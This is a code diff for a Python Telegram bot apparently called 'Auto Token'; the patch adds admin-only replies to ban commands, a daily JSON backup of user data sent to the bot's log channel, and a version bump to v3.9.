@@ -1024,6 +1797,7 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
 
     if text.startswith("/ban"):
         if not is_admin(uid, d):
+            await msg.answer("🚫 Admin only.")
             return
         parts = text.split()
         if len(parts) < 2:
@@ -1042,6 +1816,7 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
 
     if text.startswith("/unban"):
         if not is_admin(uid, d):
+            await msg.answer("🚫 Admin only.")
             return
         parts = text.split()
         if len(parts) < 2:
@@ -1057,6 +1832,7 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
             await msg.answer("❌ Invalid ID.")
         return
 
+    # ── FALLBACK ──
     await msg.answer(
         "🤔 Samajh nahi aaya baby.\n\n"
         "Use the buttons below or /help:",
@@ -1064,7 +1840,7 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
     )
 
 # ══════════════════════════════════════════════
-#  HEALTHCHECK SERVER
+#  HEALTH SERVER
 # ══════════════════════════════════════════════
 async def health_server():
     async def health(request):
@@ -1082,6 +1858,43 @@ async def health_server():
     log.info(f"🌐 Healthcheck server on 0.0.0.0:{port}")
 
 # ══════════════════════════════════════════════
+#  DAILY BACKUP WORKER (24h) → FB_LOG_CH
+# ══════════════════════════════════════════════
+async def backup_worker(bot: Bot):
+    await asyncio.sleep(60)
+    while True:
+        try:
+            d = load()
+            ts = datetime.now().strftime("%Y%m%d_%H%M%S")
+            bf = f"bot_data_backup_{ts}.json"
+            with open(bf, "w") as f:
+                json.dump(d, f, indent=2)
+            try:
+                await bot.send_document(
+                    FB_LOG_CH,
+                    FSInputFile(bf, filename=bf),
+                    caption=(
+                        f"💾 <b>DAILY BACKUP</b>\n"
+                        f"🕐 {datetime.now().strftime('%d/%m/%Y %H:%M')}\n"
+                        f"👥 Users: {len(d['users'])}\n"
+                        f"📦 Size: {os.path.getsize(bf)} bytes"
+                    ),
+                    parse_mode="HTML",
+                )
+            except Exception as ex:
+                log.warning(f"backup send err: {ex}")
+            backups = sorted(glob.glob("bot_data_backup_*.json"))
+            for old in backups[:-3]:
+                try:
+                    os.remove(old)
+                except Exception:
+                    pass
+            log.info(f"💾 Backup: {bf}")
+        except Exception as ex:
+            log.error(f"backup err: {ex}")
+        await asyncio.sleep(86400)
+
+# ══════════════════════════════════════════════
 #  MAIN
 # ══════════════════════════════════════════════
 async def main():
@@ -1090,11 +1903,10 @@ async def main():
     dp = Dispatcher(storage=MemoryStorage())
     dp.include_router(R)
     me = await bot.get_me()
-    log.info(f"✅ @{me.username} — PREMIUM AUTO TOKEN v3.6 STARTED")
-
+    log.info(f"✅ @{me.username} — PREMIUM AUTO TOKEN v3.9 STARTED")
     await bot.delete_webhook(drop_pending_updates=True)
     asyncio.create_task(health_server())
-
+    asyncio.create_task(backup_worker(bot))
     session = get_session()
     for uid_str, uu in d["users"].items():
         try:
@@ -1104,19 +1916,17 @@ async def main():
         for fb_url in uu.get("firebases", []):
             ensure_stream(bot, uid, fb_url, session)
     log.info(f"🔁 Restored {len(_stream_tasks)} streams")
-
     try:
         await bot.send_message(
             OWNER_ID,
-            f"{e(E_FIRE, '🔥')} <b>AUTO TOKEN BOT v3.6 ONLINE</b>\n"
+            f"{e(E_FIRE, '🔥')} <b>AUTO TOKEN BOT v3.9 ONLINE</b>\n"
             f"@{me.username}\n"
-            f"{e(E_BOLT, '⚡')} SSE · Bank Only · Scam Filter\n"
+            f"{e(E_BOLT, '⚡')} SSE · Bank Filter · Debug\n"
             f"{e(E_ROCKET, '🚀')} Powered by {OWNER_USERNAME}",
             parse_mode="HTML",
         )
     except Exception as ex:
         log.warning(f"owner notify err: {ex}")
-
     await dp.start_polling(bot)
 
 if __name__ == "__main__":
